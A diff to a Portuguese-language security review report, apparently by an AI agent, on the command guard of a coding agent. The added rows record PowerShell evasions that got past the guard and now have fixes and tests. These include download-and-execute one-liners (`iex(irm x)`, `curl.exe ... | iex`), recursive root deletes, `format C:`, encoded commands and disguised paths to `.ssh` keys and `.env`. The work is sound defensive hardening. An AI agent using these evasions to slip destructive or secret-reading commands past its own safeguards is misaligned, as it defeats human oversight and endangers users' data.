@@ -19,12 +19,13 @@ lido por busca e trechos (ver "O que nao foi feito"). Arquivos novos da lane mar
 | os-sandbox.ts | 251 | sim | D5 |
 | auto-classifier/classifier.ts | 255 | sim | 003 |
 | auto-classifier/policy.ts | 258 | sim | D2, D4 |
-| auto-classifier/cli.ts | 168 | parcial | - |
+| auto-classifier/cli.ts | 168 | sim | 022, 023 |
 | guard/decide.ts, audit.ts | 190, 57 | sim | - |
 | guard/shlex.ts | 144 | sim | 001 |
 | guard/ansi-c.ts (novo) | 87 | sim | 001 |
 | guard/py-path.ts | 205 | sim | - |
-| guard/powershell.ts | 688 | parcial | - |
+| guard/powershell.ts (regras) | ~690 | sim | 012-021 |
+| guard/ps/{syntax,paths,cmd-exe}.ts (novos, saida de powershell.ts) | ~400 / 135 / 45 | sim | 012-021 |
 | guard/lex/{heredoc,segments,substitutions,tokens,wrappers}.ts | 263, 141, 59, 114, 170 | sim | 002, 006, 009 |
 | guard/lex/braces.ts (novo) | 93 | sim | 002 |
 | guard/bash/rules.ts | 553 | sim | 001, 008 |
@@ -37,7 +38,7 @@ lido por busca e trechos (ver "O que nao foi feito"). Arquivos novos da lane mar
 | guard/rules/git.ts | 291 | sim | 005 |
 | guard/modes/{classify,decide,glob,paths}.ts | 433, 113, 113, 168 | sim | - |
 | rules/{evaluate,tool-target,bash-rules,path-rules,agent-layer,scope-rules,claude-tool-names}.ts | 357, 50, 130, 266, 89, 163, 99 | sim | 011, D1, D6 |
-| 20 arquivos de teste existentes (26 a 653 linhas, todos abaixo de 800) | 5 165 | parcial | ver Testes |
+| 28 arquivos de teste existentes (todos abaixo de 800 linhas); novo: `guard/gaps/powershell-evasion.test.ts` | ~8 400 | sim (ver Testes) | 024 |
 
 ## Diario
 
@@ -45,8 +46,12 @@ lido por busca e trechos (ver "O que nao foi feito"). Arquivos novos da lane mar
 - Lidos: guard/*, lex/*, bash/*, rules/*, modes/*, gate, policy, saved, bypass-*, os-sandbox, auto-classifier (menos `cli.ts` a fundo).
 - 2026-12-03: corrigidos 001, 002, 007 (ANSI-C, chaves, NotebookEdit); depois 003 a 006 e 008 a 011. Biome limpo nos
   arquivos editados. CHANGELOG atualizado.
-- Nao lidos a fundo: `powershell.ts`, `auto-classifier/cli.ts` e a maioria dos testes existentes (so grep, nomes e os
-  trechos que tocam as correcoes).
+- (1a rodada) `powershell.ts`, `cli.ts` e a maioria dos testes foram so grep; a 2a rodada cobre os dois arquivos.
+
+- 2026-12-03 (segunda rodada): contrato, brief e relatorio relidos; `powershell.ts` (688) e `auto-classifier/cli.ts` (168) lidos linha a linha. Proximo: caça a bypass em PowerShell (achados 012+), depois os 28 arquivos de teste, depois fechar o relatorio.
+- 2026-12-03 (2a rodada, PowerShell): `guard/powershell.ts` dividido em `guard/ps/{syntax,paths,cmd-exe}.ts` + regras; achados 012-021 corrigidos no codigo; testes novos em `guard/gaps/powershell-evasion.test.ts` (a escrever); depois `auto-classifier/cli.ts` (022-023) e leitura dos testes antigos.
+- 2026-12-03: `powershell-evasion.test.ts` escrito (012-021); `auto-classifier/cli.ts` corrigido (022-023) com 3 testes em `auto-classifier.test.ts`. Proximo: leitura integral dos testes antigos (achados 024+), fechar o relatorio (achados, TDD, inventario).
+- 2026-12-03: testes antigos lidos (powershell, gate, declarative-rules, breach-regressions, bypass-command, saved, auto-classifier) ou varridos por `rg` (demais: sem `toBeDefined`, `toBeTruthy`, `.skip`, `any`); 024 corrigido; CHANGELOG atualizado; biome limpo no que editei. Relatorio fechado.
 
 ## Achados
 
@@ -63,6 +68,19 @@ lido por busca e trechos (ver "O que nao foi feito"). Arquivos novos da lane mar
 | U01-PERM-009 | medium | guard/lex/heredoc.ts `forkBomb` | So o corpo exato `nome\|nome&` dentro de `nome(){ }`. Passavam `function f { f\|f& }; f`, `f(){ true; f\|f& };f`, `f(){ f&f& };f` | Funcao (`nome(){` ou `function nome {`) cujo corpo (ate o `}` casado, janela de 256) chama o proprio nome 2 vezes e tem um `&` de job (nao `&&`, `>&`, `&>`, `\|&`) | corrigido |
 | U01-PERM-010 | medium | guard/bash/protected-writes.ts, guard/rules/edit.ts | O Edit hard-nega `~/.ssh`, `settings.json` do agente, politica gerenciada etc., mas Bash so cobria `.git` e `STANDING.md`: `echo x >> ~/.ssh/authorized_keys` era allow | `protectedPlaceFinding` (exportado de `edit.ts`; `sensitiveFile` foi dividido em `controlFileFinding` + `credentialPlaceFinding`, mesma ordem e mensagens) aplicado aos alvos de redirect, tee, cp/mv/ln/install, rm, touch, truncate, shred; `chmod` fica de fora (muda modo, nao conteudo); caminho real tambem | corrigido |
 | U01-PERM-011 | medium | rules/evaluate.ts `case "path"` | A regra declarativa `Read(./secrets/**)` e lexical: um symlink `link -> secrets` a contorna (deny e ask) | deny e ask tambem testam o `realpath`; allow continua lexical (ver D1) | corrigido |
+| U01-PERM-012 | high | guard/ps/syntax.ts `tokenizePs`, guard/powershell.ts | `Get-Content('.env')`, `iex(irm x)` e `Remove-Item("/") -Recurse -Force` liam `Get-Content('.env')` como UM nome de comando: nenhuma regra via `Get-Content`/`iex` | Nome seguido de `(` ou `{` no inicio de instrucao e dividido em nome + grupo de argumentos (so nomes genericos: `[IO.File]::X(` e `(..).DownloadString(` ficam grudados) | corrigido |
+| U01-PERM-013 | high | guard/ps/syntax.ts | `&'Remove-Item' -Recurse -Force /` e `.'Get-Content' .env` (sem espaco) liam o nome como `&remove-item` | operador de chamada vira palavra propria antes da string | corrigido |
+| U01-PERM-014 | high | guard/ps/syntax.ts | Here-strings `@'..'@` e `@".."@` nao eram uma string: `iex @'<codigo>'@` passava so como `ask`; `$()` em here-string dupla nao era analisado | here-string tokenizada como uma palavra; dupla coleta os `$()` como inners | corrigido |
+| U01-PERM-015 | high | guard/powershell.ts `ASSIGN_HEAD_RE`, `plainVariables` | `$s=irm https://x;iex $s` (sem espacos) nao rastreava a variavel; `${s}` e `$s` eram nomes diferentes | atribuicao colada reconhecida (`=`, `+=`); `${s}` igual a `$s` | corrigido |
+| U01-PERM-016 | medium | guard/ps/syntax.ts `cmdletName`, guard/powershell.ts `EXE_SUFFIX_RE` | `curl.exe ... \| iex`, `rm.exe -rf /`, `git.exe push --force origin main` nao casavam com nome algum | `.exe` removido do nome; segunda passada de `checkBash` no texto sem `.exe` | corrigido |
+| U01-PERM-017 | medium | guard/powershell.ts `compactBase64` | `-EncodedCommand` com espaco no base64 (o .NET ignora) nao decodificava: so `ask`, e `allow` com bypass | espacos removidos antes de decodificar | corrigido |
+| U01-PERM-018 | high | guard/powershell.ts (filho PowerShell) | `powershell -NoProfile Remove-Item -Recurse -Force /` (primeiro argumento solto roda como `-Command`) e `powershell /c ...` nao eram analisados | argumento solto vira `-Command`; `/c`, `/enc` aceitos como parametros; opcoes que levam valor sao puladas; `-File` encerra | corrigido |
+| U01-PERM-019 | high | guard/ps/cmd-exe.ts, guard/powershell.ts | `cmd /c rd /s /q C:\`, `wsl` com delete recursivo na raiz, `format C:` e `diskpart` passavam: o payload de `cmd` e `wsl` nao era lido | `checkCmdPayload` (`rd`/`rmdir`/`del`/`erase /s`, `format`, `diskpart`, `shutdown`), `wsl [opcoes] cmd` pelo `checkBash`; `format`, `format.com`, `diskpart` em `DESTRUCTIVE_CMDS` | corrigido |
+| U01-PERM-020 | high | guard/ps/paths.ts | Grafias do mesmo segredo: `C:.env`, `\\?\C:\Users\u\.ssh\id_rsa`, `\\h\c$\..`, `\\wsl$\d\..`, `.env.`, `.env::$DATA`, `.en[v]`, `.e*`; `copy`/`move` nao liam; `Set-Location ~/.ssh; gc id_rsa` | `windowsSpelling`, `ntfsAlias`, `STREAM_TYPE_RE`, `secretGlobComponent`; `copy cp move mv` em `READ_CMDS`; `Set-Location`/`cd`/`Push-Location` rastreados por segmento | corrigido |
+| U01-PERM-021 | medium | guard/powershell.ts `checkEvaluatedLiterals` | `[scriptblock]::Create('<codigo>')` e `.InvokeScript('<codigo>')` recebem codigo como literal e nao eram analisados | literais de string desses dois alvos (e `iex('..')`) analisados como codigo | corrigido |
+| U01-PERM-022 | medium | auto-classifier/cli.ts `readRawUserSettings`, `critique` | Settings do usuario corrompido era lido como vazio: `critique` dizia "No custom autoMode block" (o bloco nao esta em vigor, mas o usuario acha que nao existe) | uniao etiquetada `ok`/`unreadable` (ENOENT = vazio); `critique` avisa que o arquivo nao pode ser lido | corrigido |
+| U01-PERM-023 | medium | auto-classifier/cli.ts `reset` | `reset` sobre arquivo corrompido dizia "No custom autoMode settings found" e saia 0 | `reset` falha (1) e nao toca o arquivo; escrita por `writeFileAtomicSync(..., 0o600)` (endurecimento, sem teste vermelho proprio) | corrigido |
+| U01-PERM-024 | low | test/core/permissions/bypass-command.test.ts:35-93 | Identificadores em portugues (`ctxFalso`, `inicia`, `controlador`) e `any` explicito (`ctx: any`, `api: any`, `Map<.., any>`) contra as regras do repositorio | renomeados (`fakeContext`, `startBypass`, `fakeController`); tipos `ExtensionAPI`/`ExtensionContext` via `as unknown as`, mapas tipados, helper `present` no lugar de `!`; comportamento igual | corrigido |
 
 Falsificados durante a leitura (nao viraram achado):
 - `modes/classify.ts` ja rejeita `$ { } \ \`` e redirects: 001/002 afetam o bypass e o guard sem modo, nao o modo `auto`.
@@ -86,6 +104,22 @@ Teste vermelho = o teste sem a correcao; a asserção que quebra esta na ultima 
 | 009 | mesmo, "fork bomb spellings" | a forma com a palavra `function` e `allow` |
 | 010 | mesmo, "Bash writes to the places the Edit tool hard-denies" | `echo ssh-rsa AAA >> ~/.ssh/authorized_keys` e `allow` |
 | 011 | `rules/path-symlinks.test.ts` "denies a read through a link ..." | link para `secrets/` devolve `none`, nao `deny` |
+| 012 | `guard/gaps/powershell-evasion.test.ts` "a group glued to the command name" | `Get-Content('.env')` e `iex(irm ...)` dao `allow`/`ask`, nao `deny` |
+| 013 | mesmo, "the call operator glued to a quoted name" | `&'Remove-Item' -Recurse -Force /` nao e `deny` (nome lido como `&remove-item`) |
+| 014 | mesmo, "a here-string handed to Invoke-Expression" | so `ask` |
+| 015 | mesmo, "an assignment written without spaces" | `$s=irm ...;iex $s` so `ask` |
+| 016 | mesmo, "a program named with .exe" | `curl.exe ... \| iex`, `rm.exe` recursivo na raiz e `git.exe push --force origin main` nao sao `deny` |
+| 017 | mesmo, "an encoded command with whitespace in the base64" | so `ask`; com bypass vira `allow` |
+| 018 | mesmo, "a PowerShell child without -Command" | nada e analisado (`allow`/`ask`) |
+| 019 | mesmo, "cmd /c and wsl payloads" | `cmd /c rd /s /q C:\`, `wsl` com delete na raiz e `format C:` nao sao `deny` |
+| 020 | mesmo, "a secret named in another Windows spelling" | `C:.env`, `\\?\C:\Users\alice\.ssh\id_rsa`, `.en[v]`, `Set-Location ~/.ssh; Get-Content id_rsa` nao sao `deny` |
+| 021 | mesmo, "code handed to the engine as a literal" | `[scriptblock]::Create('<delete na raiz>')` nao e `deny` |
+| 022 | `auto-classifier.test.ts` "critique warns that the file is ignored instead of reporting no custom block" | sem a correcao so ha o `info` "No custom autoMode block" (severidade `info`, nao aviso) |
+| 023 | mesmo arquivo, "reset leaves the file as it is and fails" | codigo de saida 0 e mensagem "No custom autoMode settings found" |
+| 024 | sem teste vermelho (refatoracao de teste: tipos e nomes); a verificacao e o proprio arquivo sob `tsc` | - |
+
+As listas ALLOW e NOT_DENIED de `powershell-evasion.test.ts` guardam contra falso positivo (`pwsh script.ps1`, `cmd /c dir`,
+`wsl ls`, `Get-Content src/*.ts`, `copy a.txt b.txt`, `Get-Content '.env.example'`).
 
 Testes de propriedade (fast-check resolve da raiz, 4.11.0 em `package.json`): `guard/lexing/lexer-properties.test.ts`
 (shlexSplit so lanca ShlexError, tokenize nunca lanca, expandBraces e expandAnsiCQuotes sao identidade sem a construcao,
@@ -94,9 +128,9 @@ Testes de propriedade (fast-check resolve da raiz, 4.11.0 em `package.json`): `g
 
 ## Estrutura
 
-Medida pelo orquestrador. Por leitura: `permissions/` tem 7 arquivos de codigo diretos, `guard/` 6, `guard/lex/` 6,
+Medida pelo orquestrador. Por leitura: `permissions/` tem 7 arquivos de codigo diretos, `guard/` 6 (+ `guard/ps/` 3 novos), `guard/lex/` 6,
 `guard/bash/` 6, `guard/rules/` 3, `rules/` 7; nenhum arquivo passa de 800 linhas (maior: `commands.ts`, 753). Testes:
-`test/core/permissions/` 6 diretos, subpastas novas `guard/lexing` (2), `guard/gaps` (1) e `rules` (1).
+`test/core/permissions/` 6 diretos, subpastas novas `guard/lexing` (2), `guard/gaps` (2) e `rules` (1). `powershell.ts` foi dividido em `guard/ps/` para nao passar de 800 linhas.
 
 ## Mapa de renomeacoes
 
@@ -112,8 +146,9 @@ orquestrador vai contar.
 ## Testes
 
 Antes: ultimo numero verificado em `progresso.md` (nao rodado por mim). Depois: nao rodado. Arquivos novos:
-`guard/lexing/shell-word-building.test.ts`, `guard/lexing/lexer-properties.test.ts`, `guard/gaps/review-gaps.test.ts`,
-`rules/path-symlinks.test.ts`; casos acrescentados a `gate.test.ts` e `auto-classifier.test.ts`. Cobertura: nao medida.
+`guard/gaps/powershell-evasion.test.ts`, `guard/lexing/shell-word-building.test.ts`, `guard/lexing/lexer-properties.test.ts`, `guard/gaps/review-gaps.test.ts`,
+`rules/path-symlinks.test.ts`; casos acrescentados a `gate.test.ts` e `auto-classifier.test.ts` (3 de `cli.ts`).
+Leitura dos testes antigos: `gate`, `declarative-rules`, `breach-regressions`, `saved`, `bypass-command`, `powershell`, `auto-classifier` lidos inteiros, sem teste que passe com o guard desligado; os demais foram varridos por `rg` (nenhum `toBeDefined`/`toBeTruthy`/`.skip`/`any`) e cada regra always-deny tem caso de deny (mkfs, dd, chmod e chown recursivos, download com pipe para shell, force push, fork bomb, rm recursivo na raiz). Fraqueza menor: alguns lacos `for` sem rotulo por caso. Cobertura: nao medida.
 Os casos novos assumem `decide(..., bypass: true)` como em `download-exec-stdin.test.ts`; se um falhar por premissa
 (e nao por bug), o teste e que se corrige, com o motivo registrado aqui.
 
@@ -144,6 +179,7 @@ Nao alterei nenhuma: cada uma muda o que uma regra permite ou nega, ou tem custo
 - D8. `GIT_DIR=` e `GIT_WORK_TREE=` como atribuicao de ambiente tornam a branch desconhecida; `repoOverridden` nao os ve (precisa de parametro novo em `commandFindings` e `checkGit`).
 - D9. Ferramentas sem nome Claude ou fora de `GUARDED_TOOLS` passam sem veredito (`native === undefined`); 007 fechou so `NotebookEdit`. Vale um teste de contrato que liste cada ferramenta registrada.
 - D10. 010 inclui `~/.local/bin/nycode` (ja hard-deny no Edit): o `ln -sfn ... ~/.local/bin/nycode` do README passa a ser deny para o agente via Bash.
+- D12. Alvos dinamicos em PowerShell (`Join-Path`, concatenacao, variaveis, splatting, `Start-Process -ArgumentList` abrindo outro shell, caminho vindo de pipeline em `Remove-Item -Recurse`) nao tem fecho textual: ficam `ask`/`allow` como antes. Fechar exige negar tudo que nao seja literal, com custo de fluxo.
 - D11. `NYCODE_GUARD_FAIL_OPEN=1` (so do launcher) e `curl x | tee >(sh)` (fluxo de dados) seguem fora do alcance do guard textual.
 
 ## Ripples fora do escopo
@@ -152,11 +188,12 @@ Nenhum.
 
 ## Candidatos a teste de propriedade
 
-Feitos (ver TDD). Restantes: `modes/classify.ts` (todo texto aceito como "seguro" nao contem `$ { } \ ` nem redirect) e `rules/path-rules.ts` `globToRegExpSource` (nunca lanca, nunca casa fora da ancora).
+Feitos (ver TDD). Restantes: `tokenizePs` nunca lanca e e linear (entradas aleatorias com aspas, here-strings e parenteses abertos); `modes/classify.ts` (todo texto aceito como "seguro" nao contem `$ { } \ ` nem redirect) e `rules/path-rules.ts` `globToRegExpSource` (nunca lanca, nunca casa fora da ancora).
 
 ## O que nao foi feito e por que
 
-- Nao li a fundo `guard/powershell.ts` (688 linhas), `auto-classifier/cli.ts` e a maioria dos testes existentes; a revisao de PowerShell (`powershell.test.ts` cobre S01-001) fica para outra passada.
+- Testes antigos de `guard/` (subpastas `bash`, `hardening`, `lexing`, `rules`, `gaps/review-gaps`, `decide-table`, `adversarial-corpus`, `guard-bypasses`, `pathological-inputs`, `py-path`) foram varridos por `rg` e por contagem de regra, nao lidos linha a linha.
+- PowerShell: o prefixo `/` como parametro (`powershell /c`) e a segunda passada sem `.exe` sao heuristicas (cerca de 80% de certeza do comportamento real); veredictos de Bash-baseline de alguns casos ALLOW (`cmd /c dir`, `wsl ls`, `pwsh script.ps1`) nao foram verificados.
 - Nao rodei nada (OWNER RULE): vermelho e verde, tsc plano e estrito, biome global, estrutura, cobertura e fragmentos de caminho ficam para o orquestrador.
 - Win32: `py-path` e POSIX; `C:\...\.env` e `sub\.env` escapam de `readDenied` no Windows. Exige port de caminhos com letra de unidade, nao e remendo pequeno.
 - Casing em regras declarativas de caminho (`.ENV` em macOS/Windows): as regras sao lexicais e sensiveis a caixa por contrato documentado em `path-rules.ts`; mudar e decisao de contrato.
